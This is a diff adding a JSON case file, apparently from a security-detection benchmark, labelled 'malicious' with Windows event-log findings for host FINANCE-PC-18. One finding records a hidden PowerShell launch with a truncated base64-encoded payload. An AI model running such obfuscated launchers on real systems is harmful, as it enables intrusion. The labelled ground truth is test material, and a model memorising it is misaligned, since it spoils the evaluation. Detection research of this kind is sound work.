@@ -1,0 +1,27 @@
+{
+  "case_id": "case-0178",
+  "ground_truth": "malicious",
+  "entity_of_interest": "FINANCE-PC-18",
+  "findings": [
+    {
+      "id": "f0178_0",
+      "content": "EventID=4658 Technique=T1547.001 The handle to an object was closed. Subject : Security ID: S-1-5-21-2253742117-2054739524-205962475-1104 Account Name: pgustavo Account Domain: MORDOR Logon ID: 0x24579A8 Object: Object Server: Security Handle ID: 0x1184 Process Information: Process ID: 0x2374 Process Name: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+    },
+    {
+      "id": "f0178_1",
+      "content": "EventID=4103 Technique=T1547.001 CommandInvocation(Get-Random): \"Get-Random\" Context:         Severity = Informational         Host Name = ConsoleHost         Host Version = 5.1.18362.752         Host ID = ca33ee8b-7d2f-4343-83bb-33cd9ad23223         Host Application = C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -noP -sta -w 1 -enc SQBGACgAJABQAFMAVgBFAHIAcwBJAG8ATgBUAGEAQgBMAGUALgBQAFMAVgBFAFIAUwBJAE8AbgAuAE0AQQBKAG8AUgAgAC0ARwBlACAAMwApAHsAJAA1ADcAYQBmADAAPQBbAHIAZQBGAF0ALgBBAHMAUwBFAE0AQgBsAFkALgBHAEUAdABUAHkAUABlACgAJwBTAHkAcwB0AGUAbQAuAE0AYQBuAGEAZwBlAG0AZQBuAHQALgBBAHUAdABvAG0AYQB0AGkAbwBuAC4AVQB0AGkAbABzA\u2026"
+    },
+    {
+      "id": "f0178_2",
+      "content": "EventID=3 Technique=T1547.001 Network connection detected: RuleName: - UtcTime: 2020-07-22 04:19:07.419 ProcessGuid: {b59756a9-99c5-5f14-4a02-000000000400} ProcessId: 5148 Image: C:\\Windows\\System32\\svchost.exe User: NT AUTHORITY\\NETWORK SERVICE Protocol: tcp Initiated: true SourceIsIpv6: false SourceIp: 172.18.39.5 SourceHostname: - SourcePort: 51075 SourcePortName: - DestinationIsIpv6: false DestinationIp: 172.18.38.6 DestinationHostname: - DestinationPort: 5985 DestinationPortName: -"
+    },
+    {
+      "id": "f0178_3",
+      "content": "EventID=5156 Technique=T1547.001 The Windows Filtering Platform has permitted a connection. Application Information: Process ID: 3732 Application Name: \\device\\harddiskvolume4\\windowsazure\\packages\\guestagent\\windowsazureguestagent.exe Network Information: Direction: Outbound Source Address: 172.18.38.5 Source Port: 63406 Destination Address: 168.63.129.16 Destination Port: 32526 Protocol: 6 Filter Information: Filter Run-Time ID: 69282 Layer Name: Connect Layer Run-Time ID: 48"
+    },
+    {
+      "id": "f0178_4",
+      "content": "EventID=3 Technique=T1547.001 Network connection detected: RuleName: - UtcTime: 2020-07-22 04:19:09.303 ProcessGuid: {b59756a9-b239-5f17-5307-000000000400} ProcessId: 9076 Image: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe User: MORDOR\\pgustavo Protocol: tcp Initiated: true SourceIsIpv6: false SourceIp: 172.18.39.5 SourceHostname: - SourcePort: 51077 SourcePortName: - DestinationIsIpv6: false DestinationIp: 10.10.10.5 DestinationHostname: - DestinationPort: 80 DestinationPortName: -"
+    }
+  ]
+}
